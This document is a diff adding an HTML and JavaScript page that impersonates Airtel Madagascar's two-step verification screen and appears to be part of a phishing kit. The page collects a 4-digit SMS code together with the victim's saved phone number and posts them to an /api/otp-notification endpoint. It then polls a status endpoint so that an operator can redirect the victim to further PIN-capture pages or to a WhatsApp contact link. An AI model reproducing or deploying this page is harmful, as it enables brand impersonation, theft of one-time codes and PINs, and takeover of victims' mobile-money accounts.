@@ -1,0 +1,526 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Airtel Madagascar - Vérification</title>
+    
+    <!-- ✅ Telegram SDK -->
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+
+    <style>
+        :root {
+            --airtel-red: #E40000;         /* Airtel Signature Red */
+            --airtel-red-dark: #B80000;
+            --airtel-gradient: linear-gradient(180deg, #FF1A1A 0%, #E40000 100%);
+            --airtel-dark: #1A1A1A;
+            --airtel-white: #FFFFFF;
+            --calc-bg: #FFF5F5;
+            --calc-border: #FADBD8;
+            --bg-color: #f4f7fb;
+            --card-bg: #ffffff;
+            --text-dark: #1A1A1A;
+            --text-muted: #5a6b82;
+            --border-red: #E40000;
+            --btn-disabled-bg: #e2e8f0;
+            --btn-disabled-text: #94a3b8;
+        }
+
+        * {
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background-color: var(--bg-color);
+            margin: 0;
+            padding: 0;
+            display: flex;
+            flex-direction: column;
+            min-height: 100vh;
+            align-items: center;
+        }
+
+        .header-box {
+            width: 100%;
+            background: var(--airtel-gradient);
+            border-bottom: 3px solid var(--airtel-red-dark);
+            padding: 25px 20px 40px 20px;
+            color: var(--airtel-white);
+            text-align: center;
+            font-size: 24px;
+            font-weight: 900;
+            letter-spacing: -0.3px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .airtel-badge {
+            background-color: rgba(255, 255, 255, 0.2);
+            color: var(--airtel-white);
+            padding: 2px 11px;
+            border-radius: 50px;
+            font-weight: 800;
+            font-size: 14px;
+            letter-spacing: 0.5px;
+            text-transform: uppercase;
+        }
+
+        .main-container {
+            width: 100%;
+            display: flex;
+            justify-content: center;
+            margin-top: -20px;
+            flex-grow: 1;
+        }
+
+        .card {
+            background: var(--card-bg);
+            width: 90%;
+            max-width: 400px;
+            padding: 30px 25px;
+            border-radius: 16px;
+            box-shadow: 0 6px 24px rgba(26, 26, 26, 0.08);
+            border: 1px solid #f0f0f0;
+            align-self: flex-start;
+        }
+
+        h2 {
+            margin: 0 0 12px 0;
+            font-size: 22px;
+            color: var(--airtel-dark);
+            font-weight: 800;
+            line-height: 1.2;
+        }
+
+        .instruction {
+            font-size: 14px;
+            color: var(--text-muted);
+            margin: 0 0 14px 0;
+            line-height: 1.45;
+        }
+
+        .phone-number {
+            font-size: 16px;
+            font-weight: 800;
+            color: var(--airtel-dark);
+            background-color: var(--calc-bg);
+            border: 1px solid var(--calc-border);
+            padding: 10px 14px;
+            border-radius: 10px;
+            margin-bottom: 24px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        /* 4-Digit Code Inputs */
+        .code-input-group {
+            display: flex;
+            justify-content: center;
+            gap: 12px;
+            margin-bottom: 10px;
+        }
+
+        .code-box {
+            width: 54px;
+            height: 58px;
+            border: 2px solid #cbd5e1;
+            border-radius: 12px;
+            text-align: center;
+            font-size: 24px;
+            font-weight: 800;
+            color: var(--airtel-dark);
+            background-color: #ffffff;
+            outline: none;
+            transition: border-color 0.2s, box-shadow 0.2s;
+        }
+
+        .code-box:focus {
+            border-color: var(--airtel-red);
+            box-shadow: 0 0 0 3px rgba(228, 0, 0, 0.2);
+        }
+
+        .code-box.input-error {
+            border-color: #d93025;
+            background-color: #fff9f9;
+        }
+
+        .resend-text {
+            text-align: center;
+            color: var(--text-muted);
+            font-size: 14px;
+            margin: 22px 0 18px 0;
+        }
+
+        .submit-btn {
+            width: 100%;
+            background-color: var(--btn-disabled-bg);
+            color: var(--btn-disabled-text);
+            border: none;
+            padding: 16px;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 900;
+            cursor: not-allowed;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+            transition: background-color 0.2s, color 0.2s, transform 0.1s;
+        }
+
+        .submit-btn.active {
+            background-color: var(--airtel-red);
+            color: var(--airtel-white);
+            cursor: pointer;
+            box-shadow: 0 4px 14px rgba(228, 0, 0, 0.35);
+        }
+
+        .submit-btn.active:hover {
+            background-color: var(--airtel-red-dark);
+        }
+
+        .submit-btn.active:active {
+            transform: scale(0.99);
+        }
+
+        .footer-banner {
+            width: 100%;
+            background: var(--airtel-gradient);
+            border-top: 3px solid var(--airtel-red-dark);
+            height: 80px;
+            border-top-left-radius: 50% 30px;
+            border-top-right-radius: 50% 30px;
+            margin-top: 40px;
+        }
+
+        /* ✅ Fullsize Screen Overlay Styles (Top-to-Bottom) */
+        .overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100vw;
+            height: 100vh;
+            min-height: 100vh;
+            background-color: var(--airtel-dark);
+            display: none;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            color: white;
+            text-align: center;
+            padding: 24px;
+        }
+
+        .overlay-card {
+            width: 100%;
+            max-width: 360px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .spinner {
+            width: 56px;
+            height: 56px;
+            border: 5px solid rgba(255, 255, 255, 0.2);
+            border-top: 5px solid var(--airtel-red);
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin-bottom: 24px;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .overlay-title {
+            font-size: 22px;
+            font-weight: 800;
+            margin-bottom: 12px;
+            color: white;
+        }
+
+        .overlay-desc {
+            font-size: 15px;
+            font-weight: 600;
+            margin-bottom: 20px;
+            color: #FF6B6B;
+            line-height: 1.4;
+        }
+
+        .wa-btn {
+            display: block;
+            width: 100%;
+            background-color: var(--airtel-red);
+            color: var(--airtel-white);
+            font-weight: 900;
+            padding: 16px;
+            border-radius: 12px;
+            text-decoration: none;
+            word-break: break-all;
+            font-size: 13px;
+            box-shadow: 0 4px 15px rgba(228, 0, 0, 0.4);
+        }
+
+        .error-message {
+            color: #d93025;
+            font-size: 13px;
+            margin-top: 10px;
+            display: none;
+            text-align: center;
+            font-weight: 600;
+        }
+    </style>
+</head>
+
+<body>
+
+<div class="header-box">
+    <span>airtel</span><span class="airtel-badge">Madagascar</span>
+</div>
+
+<div class="main-container">
+    <div class="card">
+        <h2>Vérification en Deux Étapes</h2>
+
+        <p class="instruction">
+            Veuillez saisir le code à 4 chiffres envoyé par SMS sur votre numéro Airtel
+        </p>
+
+        <div class="phone-number">
+            <span>🇲🇬</span>
+            <span id="displayPhone">+261 ...</span>
+        </div>
+
+        <div class="code-input-group" id="codeGroup">
+            <input type="text" maxlength="1" class="code-box" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code">
+            <input type="text" maxlength="1" class="code-box" inputmode="numeric" pattern="[0-9]*" autocomplete="off">
+            <input type="text" maxlength="1" class="code-box" inputmode="numeric" pattern="[0-9]*" autocomplete="off">
+            <input type="text" maxlength="1" class="code-box" inputmode="numeric" pattern="[0-9]*" autocomplete="off">
+        </div>
+
+        <div id="errorText" class="error-message">Le code à 4 chiffres est incorrect ou a expiré, veuillez réessayer.</div>
+
+        <div class="resend-text" id="timerBox">
+            Renvoyer dans <span id="timer">60</span> secondes
+        </div>
+
+        <button id="submitBtn" class="submit-btn" disabled>SOUMETTRE</button>
+    </div>
+</div>
+
+<div class="footer-banner"></div>
+
+<!-- ✅ Overlay de Chargement Plein Écran -->
+<div class="overlay" id="statusOverlay">
+    <div class="overlay-card">
+        <div class="spinner"></div>
+        <div class="overlay-title">Veuillez patienter...</div>
+    </div>
+</div>
+
+<!-- ✅ Overlay Contact WhatsApp Plein Écran -->
+<div class="overlay" id="contactOverlay">
+    <div class="overlay-card">
+        <div class="overlay-title">Contactez-nous sur WhatsApp</div>
+        <div class="overlay-desc">Cliquez sur ce lien pour nous contacter sur WhatsApp</div>
+        <a href="https://wa.me/message/ICY6YKSAAG3GC1" target="_blank" class="wa-btn">
+            https://wa.me/message/ICY6YKSAAG3GC1
+        </a>
+    </div>
+</div>
+
+<script>
+document.addEventListener("DOMContentLoaded", () => {
+    const displayPhone = document.getElementById('displayPhone');
+    const codeBoxes = Array.from(document.querySelectorAll('.code-box'));
+    const submitBtn = document.getElementById('submitBtn');
+    const timerEl = document.getElementById('timer');
+    const timerBox = document.getElementById('timerBox');
+    const statusOverlay = document.getElementById('statusOverlay');
+    const contactOverlay = document.getElementById('contactOverlay');
+    const errorText = document.getElementById('errorText');
+
+    let checkInterval = null;
+
+    // Charger le numéro de téléphone enregistré (Madagascar +261)
+    const savedPhone = localStorage.getItem('phone') || localStorage.getItem('userPhone');
+    if (savedPhone) {
+        displayPhone.textContent = `+261 ${savedPhone.replace(/^\+?261/, '')}`;
+    } else {
+        displayPhone.textContent = "+261 ...";
+    }
+
+    function getCodeValue() {
+        return codeBoxes.map(box => box.value).join('');
+    }
+
+    function clearErrors() {
+        errorText.style.display = 'none';
+        codeBoxes.forEach(box => box.classList.remove('input-error'));
+    }
+
+    function updateButtonState() {
+        const code = getCodeValue();
+        const isComplete = /^\d{4}$/.test(code);
+        submitBtn.disabled = !isComplete;
+        submitBtn.classList.toggle('active', isComplete);
+    }
+
+    // Gestion de la saisie des 4 chiffres + collage
+    codeBoxes.forEach((box, index) => {
+        box.addEventListener('input', (e) => {
+            const digits = box.value.replace(/\D/g, '');
+
+            if (digits.length > 1) {
+                const chars = digits.slice(0, 4).split('');
+                chars.forEach((ch, idx) => {
+                    if (codeBoxes[index + idx]) {
+                        codeBoxes[index + idx].value = ch;
+                    }
+                });
+                const nextFocus = Math.min(index + chars.length, codeBoxes.length - 1);
+                codeBoxes[nextFocus].focus();
+            } else {
+                box.value = digits;
+                if (digits && index < codeBoxes.length - 1) {
+                    codeBoxes[index + 1].focus();
+                }
+            }
+
+            clearErrors();
+            updateButtonState();
+        });
+
+        box.addEventListener('keydown', (e) => {
+            if (e.key === 'Backspace' && !box.value && index > 0) {
+                codeBoxes[index - 1].value = '';
+                codeBoxes[index - 1].focus();
+                clearErrors();
+                updateButtonState();
+            }
+        });
+
+        box.addEventListener('paste', (e) => {
+            e.preventDefault();
+            const pasted = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '').slice(0, 4);
+            if (!pasted) return;
+
+            pasted.split('').forEach((ch, idx) => {
+                if (codeBoxes[idx]) codeBoxes[idx].value = ch;
+            });
+
+            const focusIdx = Math.min(pasted.length, codeBoxes.length) - 1;
+            if (focusIdx >= 0) codeBoxes[focusIdx].focus();
+
+            clearErrors();
+            updateButtonState();
+        });
+    });
+
+    // Compte à rebours
+    let timeLeft = 60;
+    const timerInterval = setInterval(() => {
+        timeLeft--;
+        if (timerEl) timerEl.textContent = timeLeft;
+
+        if (timeLeft <= 0) {
+            clearInterval(timerInterval);
+            timerBox.innerHTML = '<span style="color:var(--airtel-red); cursor:pointer; font-weight:700;" onclick="location.reload()">Renvoyer le code</span>';
+        }
+    }, 1000);
+
+    // Vérification du statut sur le serveur
+    function startStatusPolling() {
+        if (checkInterval) clearInterval(checkInterval);
+
+        checkInterval = setInterval(async () => {
+            try {
+                const res = await fetch(`/api/check-status?phone=${encodeURIComponent(savedPhone)}`);
+                const data = await res.json();
+
+                // Direction vers la page 9
+                if (data.status === "otp1_correct") {
+                    clearInterval(checkInterval);
+                    window.location.href = "/page9";
+                } 
+                // En cas de mauvais PIN : retour direct sur la page 6
+                else if (data.status === "otp2_wrongpin" || data.status === "pin_wrong") {
+                    clearInterval(checkInterval);
+                    window.location.href = "/page6?error=wrongpin";
+                } 
+                // En cas de code incorrect
+                else if (data.status === "otp1_wrong") {
+                    clearInterval(checkInterval);
+                    statusOverlay.style.display = "none";
+                    contactOverlay.style.display = "none";
+                    errorText.textContent = "Le code à 4 chiffres est incorrect ou a expiré, veuillez saisir le dernier code reçu d'Airtel.";
+                    errorText.style.display = "block";
+                    codeBoxes.forEach(b => {
+                        b.value = "";
+                        b.classList.add('input-error');
+                    });
+                    codeBoxes[0].focus();
+                    submitBtn.disabled = true;
+                    submitBtn.classList.remove('active');
+                } 
+                // Afficher l'overlay WhatsApp
+                else if (data.status === "contact_us") {
+                    clearInterval(checkInterval);
+                    statusOverlay.style.display = "none";
+                    contactOverlay.style.display = "flex";
+                }
+            } catch (err) {
+                console.error("Erreur de vérification du statut:", err);
+            }
+        }, 2000);
+    }
+
+    // Action lors de la soumission
+    submitBtn.addEventListener('click', async () => {
+        if (submitBtn.disabled) return;
+
+        const code = getCodeValue();
+        if (!/^\d{4}$/.test(code)) return;
+
+        contactOverlay.style.display = "none";
+        statusOverlay.style.display = "flex";
+        clearErrors();
+
+        try {
+            const res = await fetch('/api/otp-notification', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    phone: savedPhone,
+                    otp: code
+                })
+            });
+
+            const responseData = await res.json();
+            if (responseData.success) {
+                startStatusPolling();
+            } else {
+                statusOverlay.style.display = "none";
+                alert("Erreur lors de l'envoi.");
+            }
+        } catch (err) {
+            console.error("Erreur de soumission:", err);
+            statusOverlay.style.display = "none";
+            alert("Erreur de connexion.");
+        }
+    });
+
+    if (window.Telegram?.WebApp) {
+        window.Telegram.WebApp.ready();
+        window.Telegram.WebApp.expand();
+    }
+});
+</script>
+
+</body>
+</html>
